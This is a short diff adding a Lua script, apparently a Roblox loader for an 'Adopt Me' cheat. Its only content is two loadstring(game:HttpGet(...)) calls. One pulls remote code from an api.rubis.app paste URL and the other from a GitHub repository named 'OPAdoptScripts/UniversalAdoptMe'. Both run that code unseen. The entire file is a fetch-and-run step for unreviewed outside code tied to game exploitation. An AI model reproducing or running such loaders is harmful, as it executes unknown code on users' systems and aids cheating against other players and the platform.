@@ -1,0 +1,20 @@
+-- Main Script
+local success, err = pcall(function()
+    loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/3PyrAscorMZIcmK5/raw", true))()
+end)
+
+if not success then
+    warn("Main script failed to load:", err)
+end
+
+-- Wait before loading GUI
+task.wait(5)
+
+-- GUI Script
+local success2, err2 = pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/OPAdoptScripts/UniversalAdoptMe/refs/heads/main/Gui"))()
+end)
+
+if not success2 then
+    warn("GUI script failed to load:", err2)
+end
